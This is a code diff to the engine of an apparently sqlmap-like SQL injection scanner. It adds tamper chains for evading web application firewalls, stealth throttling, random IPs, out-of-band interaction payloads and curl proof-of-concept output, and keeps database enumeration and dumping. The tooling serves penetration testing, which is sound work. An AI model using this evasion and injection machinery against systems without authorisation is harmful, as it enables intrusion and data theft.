@@ -5,16 +5,25 @@ import (
 	"fmt"
 	"net/http"
 	"strings"
+	"time"
 
-	"github.com/fatih/color"
 	"github.com/SobhanYasami/sqlex/internal/config"
 	"github.com/SobhanYasami/sqlex/internal/detection"
 	"github.com/SobhanYasami/sqlex/internal/enumeration"
+	"github.com/SobhanYasami/sqlex/internal/oast"
 	"github.com/SobhanYasami/sqlex/internal/payloads"
+	"github.com/SobhanYasami/sqlex/internal/report"
 	"github.com/SobhanYasami/sqlex/internal/request"
 	"github.com/SobhanYasami/sqlex/internal/session"
+	"github.com/SobhanYasami/sqlex/internal/tamper"
+	"github.com/SobhanYasami/sqlex/internal/throttle"
 	"github.com/SobhanYasami/sqlex/internal/utils"
+	"github.com/SobhanYasami/sqlex/internal/waf"
+	"github.com/fatih/color"
 )
+
+// Version is stamped by cmd/sqlex at startup and used in JSONL findings.
+var Version = "dev"
 
 var (
 	bold   = color.New(color.Bold)
@@ -31,6 +40,11 @@ type Engine struct {
 	sess   *session.Session
 	client *request.Client
 	enum   *enumeration.Enumerator
+	// Found reports whether any injection was confirmed; the CLI turns this
+	// into an exit code so sqlex can gate a pipeline.
+	Found        bool
+	start        time.Time
+	wafAnnounced bool
 }
 
 func New(cfg *config.Config) (*Engine, error) {
@@ -47,12 +61,36 @@ func New(cfg *config.Config) (*Engine, error) {
 
 	sess := session.New()
 
+	// Payload mutation chain (WAF evasion).
+	chain, err := tamper.Parse(cfg.Tamper)
+	if err != nil {
+		return nil, err
+	}
+	rs.SetTamper(chain)
+
+	// Request pacing / circuit breaker.
+	topts := throttle.Options{
+		Delay:    cfg.Delay,
+		Jitter:   cfg.Jitter,
+		RandomIP: cfg.RandomIP,
+		Notify: func(msg string) {
+			yellow.Fprintf(color.Output, "[THROTTLE] %s\n", msg)
+		},
+	}
+	if cfg.Stealth {
+		st := throttle.StealthOptions(cfg.Delay)
+		st.Notify = topts.Notify
+		topts = st
+	}
+	rs.Throttle = throttle.New(topts)
+
 	return &Engine{
 		cfg:    cfg,
 		rs:     rs,
 		sess:   sess,
 		client: client,
 		enum:   enumeration.New(sess),
+		start:  time.Now(),
 	}, nil
 }
 
@@ -76,6 +114,19 @@ func (e *Engine) Run(ctx context.Context) error {
 			headers.Set("User-Agent", ua)
 		}
 		e.rs.RandomAgentHdr = headers
+	}
+
+	// Out-of-band client setup.
+	if cfg.Technique&config.TechniqueOOB != 0 || cfg.OASTDomain != "" {
+		if err := e.setupOAST(ctx); err != nil {
+			yellow.Fprintf(color.Output, "[WARNING] OOB disabled: %s\n", err)
+			cfg.Technique &^= config.TechniqueOOB
+		}
+	}
+
+	if !e.rs.GetTamper().Empty() {
+		cyan.Fprintf(color.Output, "[INFO] tamper chain: %s\n",
+			strings.Join(e.rs.TamperNames(), " -> "))
 	}
 
 	// Session file paths
@@ -106,6 +157,9 @@ func (e *Engine) Run(ctx context.Context) error {
 	injectionOrder := orderedInjectionTypes(pts)
 
 	injFound := false
+	// Distinguish "target refused every request" from "target is not
+	// injectable": the two need different exit codes and different next steps.
+	attempted, unreachable := 0, 0
 	var injResult *detection.InjectionResult
 
 	for _, injType := range injectionOrder {
@@ -123,17 +177,25 @@ func (e *Engine) Run(ctx context.Context) error {
 
 			paramAlreadyTested := payloadCount > 0
 
+			attempted++
 			basicRes, err := detection.BasicCheck(
 				ctx, cfg, e.rs, e.client, param, injType, headers,
 				payloadCount, paramAlreadyTested,
 			)
 			if err != nil {
 				red.Fprintf(color.Error, "[ERROR] %s\n", err)
+				unreachable++
 				continue
 			}
 
 			base := basicRes.Base
 			if base == nil {
+				unreachable++
+				continue
+			}
+			if !base.OK && base.ErrorMsg != "" {
+				red.Fprintf(color.Error, "[ERROR] %s: %s\n", param.Key, base.ErrorMsg)
+				unreachable++
 				continue
 			}
 
@@ -141,6 +203,7 @@ func (e *Engine) Run(ctx context.Context) error {
 				// Already tested this parameter in a prior session; skip basic check
 			}
 
+			e.announceWAF(basicRes.WAF)
 			printParamInfo(param, injType, basicRes)
 
 			res, err := detection.CheckInjections(
@@ -175,7 +238,9 @@ func (e *Engine) Run(ctx context.Context) error {
 				e.rs.Cases = res.Cases
 			}
 
+			e.Found = true
 			printInjectionFound(res)
+			e.emitFinding(res, injType, headers)
 			break
 		}
 		if injFound {
@@ -183,13 +248,30 @@ func (e *Engine) Run(ctx context.Context) error {
 		}
 	}
 
+	if attempted > 0 && unreachable == attempted {
+		e.printRunStats()
+		return fmt.Errorf("target unreachable: every request to %s failed", cfg.URL)
+	}
+
 	if !injFound || injResult == nil {
 		red.Fprintln(color.Output, "\n[CRITICAL] no injectable parameters found")
+		e.printRunStats()
+		if e.rs.WAF.Detected || e.rs.WAF.Blocked {
+			yellow.Fprintf(color.Output,
+				"[HINT] %s is in the request path. Retry with --auto-tamper, or --tamper %s --stealth\n",
+				e.rs.WAF.Name, strings.Join(waf.SuggestTampers(e.rs.WAF.Name), ","))
+		}
 		return nil
 	}
 
 	// Resolve vector and vectorType for enumeration
 	vector, vectorType := resolveVector(e.rs)
+	if vectorType == "" && e.rs.GetVector("oob_vector") != "" && wantsEnumeration(cfg) {
+		yellow.Fprintln(color.Output,
+			"[WARNING] only an out-of-band vector is available; data extraction needs -t B, E or T")
+		e.printRunStats()
+		return nil
+	}
 	base := injResult.Base
 	attack01 := injResult.BooleanFalseAttack
 	if attack01 == nil {
@@ -297,7 +379,189 @@ func (e *Engine) Run(ctx context.Context) error {
 		}
 	}
 
+	e.printRunStats()
 	return nil
+}
+
+// setupOAST creates the interactsh (or static collaborator) client.
+func (e *Engine) setupOAST(ctx context.Context) error {
+	cfg := e.cfg
+	if cfg.OASTDomain != "" {
+		e.rs.OAST = oast.NewStatic(cfg.OASTDomain)
+		cyan.Fprintf(color.Output, "[INFO] OOB payloads will target '%s' (manual correlation)\n", cfg.OASTDomain)
+		return nil
+	}
+	httpClient := &http.Client{Transport: e.client.HTTP.Transport, Timeout: 20 * time.Second}
+	oc, err := oast.New(ctx, cfg.OASTServer, cfg.OASTToken, httpClient)
+	if err != nil {
+		return err
+	}
+	e.rs.OAST = oc
+	cyan.Fprintf(color.Output, "[INFO] OOB domain: %s\n", oc.Domain())
+	return nil
+}
+
+// announceWAF prints the WAF verdict once and applies --auto-tamper.
+func (e *Engine) announceWAF(res waf.Result) {
+	if e.wafAnnounced {
+		return
+	}
+	if !res.Detected && !res.Blocked {
+		return
+	}
+	e.wafAnnounced = true
+	if res.Detected {
+		yellow.Fprintf(color.Output, "[WARNING] WAF/IPS detected: %s (%s)\n", res.Name, res.Evidence)
+	} else {
+		yellow.Fprintf(color.Output, "[WARNING] requests are being blocked by an unidentified WAF/IPS (%s)\n", res.Evidence)
+	}
+	if !e.cfg.AutoTamper || e.cfg.Tamper != "" {
+		if e.rs.GetTamper().Empty() {
+			yellow.Fprintf(color.Output, "[HINT] try --auto-tamper (suggested chain: %s)\n",
+				strings.Join(res.Tampers, ","))
+		}
+		return
+	}
+	chain, err := tamper.Parse(strings.Join(res.Tampers, ","))
+	if err != nil {
+		return
+	}
+	e.rs.SetTamper(chain)
+	e.rs.Throttle.Reset()
+	green.Fprintf(color.Output, "[INFO] auto-tamper enabled: %s\n", strings.Join(chain.Names(), " -> "))
+}
+
+// emitFinding writes the JSONL record, optional markdown report, and prints a
+// copy-pasteable curl proof of concept.
+func (e *Engine) emitFinding(res *detection.InjectionResult, injType string, headers http.Header) {
+	cfg := e.cfg
+	f := report.New(Version)
+	f.Target = cfg.URL
+	f.Host = report.Host(cfg.URL)
+	f.Method = "GET"
+	if cfg.Data != "" {
+		f.Method = "POST"
+	}
+	f.Parameter = res.Parameter.Key
+	f.ParamType = injType
+	f.Technique = res.PayloadType
+	f.Title = res.Title
+	f.DBMS = res.Backend
+	f.Payload = res.Payload
+	f.Vector = res.PreparedVector
+	f.Tampers = e.rs.TamperNames()
+	f.Confidence = res.Confidence
+	if f.Confidence == "" {
+		f.Confidence = "tentative"
+	}
+	f.Evidence = res.Evidence
+	f.OOBDomain = res.OOBDomain
+	if e.rs.WAF.Detected || e.rs.WAF.Blocked {
+		f.WAF = e.rs.WAF.Name
+	}
+	f.Requests = e.rs.ReqCounter.Load()
+	f.ElapsedSecs = time.Since(e.start).Seconds()
+
+	f.SecondURL = cfg.SecondURL
+
+	// Rebuild the exact injected request for the PoC, plus a matched control
+	// request whose only difference is that the injected condition is false.
+	f.CurlPoC = e.buildPoC(res, injType, headers, res.Payload)
+	if control := controlPayload(res, int(cfg.TimeSec.Seconds())); control != "" {
+		f.CurlControl = e.buildPoC(res, injType, headers, control)
+	}
+
+	if res.Evidence != "" {
+		fmt.Fprintf(color.Output, "  Evidence : %s\n", res.Evidence)
+	}
+	bold.Fprintf(color.Output, "\n[POC] %s\n\n", f.CurlPoC)
+
+	if cfg.OutputJSON != "" {
+		if err := report.Append(cfg.OutputJSON, f); err != nil {
+			red.Fprintf(color.Error, "[ERROR] --output-json: %s\n", err)
+		} else {
+			cyan.Fprintf(color.Output, "[INFO] finding appended to %s\n", cfg.OutputJSON)
+		}
+	}
+	if cfg.ReportFile != "" {
+		if err := report.WriteMarkdown(cfg.ReportFile, f); err != nil {
+			red.Fprintf(color.Error, "[ERROR] --report: %s\n", err)
+		} else {
+			cyan.Fprintf(color.Output, "[INFO] markdown report written to %s\n", cfg.ReportFile)
+		}
+	}
+}
+
+// buildPoC renders one reproducible request for the given payload.
+func (e *Engine) buildPoC(res *detection.InjectionResult, injType string, headers http.Header, payload string) string {
+	cfg := e.cfg
+	pocURL, pocData := cfg.URL, cfg.Data
+	pocHeaders := headers.Clone()
+	if pocHeaders == nil {
+		pocHeaders = make(http.Header)
+	}
+	method := "GET"
+	if cfg.Data != "" {
+		method = "POST"
+	}
+	if c := e.rs.GetTamper(); !c.Empty() {
+		payload = c.Apply(payload)
+	}
+	switch injType {
+	case "GET":
+		pocURL = utils.PrepareAttackRequest(cfg.URL, payload, res.Parameter, injType,
+			e.rs.IsJSON, e.rs.IsMultipart, e.rs.IsXML, cfg.SkipURLEnc, res.Backend)
+	case "POST":
+		pocData = utils.PrepareAttackRequest(cfg.Data, payload, res.Parameter, injType,
+			e.rs.IsJSON, e.rs.IsMultipart, e.rs.IsXML, cfg.SkipURLEnc, res.Backend)
+	case "COOKIE", "HEADER":
+		hdrStr := utils.PrepareAttackRequest(headersToStr(headers), payload, res.Parameter, injType,
+			e.rs.IsJSON, e.rs.IsMultipart, e.rs.IsXML, cfg.SkipURLEnc, res.Backend)
+		pocHeaders = strToHeaders(hdrStr)
+	}
+	return report.Curl(method, pocURL, pocData, pocHeaders)
+}
+
+// controlPayload renders the same vector with a condition that is false, so a
+// triager can diff the two responses. Returns "" when the technique has no
+// meaningful control request.
+func controlPayload(res *detection.InjectionResult, sleepSec int) string {
+	if res.PreparedVector == "" || !strings.Contains(res.PreparedVector, "[INFERENCE]") {
+		return ""
+	}
+	switch res.PayloadType {
+	case "boolean-based blind", "error-based":
+		return strings.ReplaceAll(res.PreparedVector, "[INFERENCE]", "1=2")
+	case "time-based blind", "stacked queries":
+		p := strings.ReplaceAll(res.PreparedVector, "[INFERENCE]", "1=2")
+		return strings.ReplaceAll(p, "[SLEEPTIME]", fmt.Sprintf("%d", sleepSec))
+	}
+	return ""
+}
+
+// printRunStats summarises request volume and blocking for the operator.
+func (e *Engine) printRunStats() {
+	reqs, blocked, limited := e.rs.Throttle.Stats()
+	if reqs == 0 {
+		reqs = e.rs.ReqCounter.Load()
+	}
+	fmt.Fprintf(color.Output, "\n[STATS] %d requests in %.1fs", reqs, time.Since(e.start).Seconds())
+	if blocked > 0 {
+		yellow.Fprintf(color.Output, " | %d blocked", blocked)
+	}
+	if limited > 0 {
+		yellow.Fprintf(color.Output, " | %d rate-limited", limited)
+	}
+	fmt.Fprintln(color.Output)
+	if reason := e.rs.Throttle.Tripped(); reason != "" {
+		red.Fprintf(color.Output, "[ABORTED] %s — stop and change source IP or tamper chain before continuing\n", reason)
+	}
+}
+
+// wantsEnumeration reports whether the operator asked for any data extraction.
+func wantsEnumeration(cfg *config.Config) bool {
+	return cfg.GetBanner || cfg.CurrentUser || cfg.CurrentDB || cfg.Hostname ||
+		cfg.GetDBs || cfg.GetTables || cfg.GetColumns || cfg.Dump || cfg.CountOnly
 }
 
 // buildHeaders merges cfg.Headers and cfg.Cookie into a single http.Header.
@@ -331,6 +595,20 @@ func headersToStr(h http.Header) string {
 		}
 	}
 	return sb.String()
+}
+
+// strToHeaders parses newline-separated "Key: Value" text into an http.Header.
+func strToHeaders(s string) http.Header {
+	h := make(http.Header)
+	for _, line := range strings.Split(s, "\n") {
+		line = strings.TrimSpace(line)
+		idx := strings.Index(line, ":")
+		if idx < 0 {
+			continue
+		}
+		h.Add(strings.TrimSpace(line[:idx]), strings.TrimSpace(line[idx+1:]))
+	}
+	return h
 }
 
 // orderedInjectionTypes returns injection types with custom-marker types first.
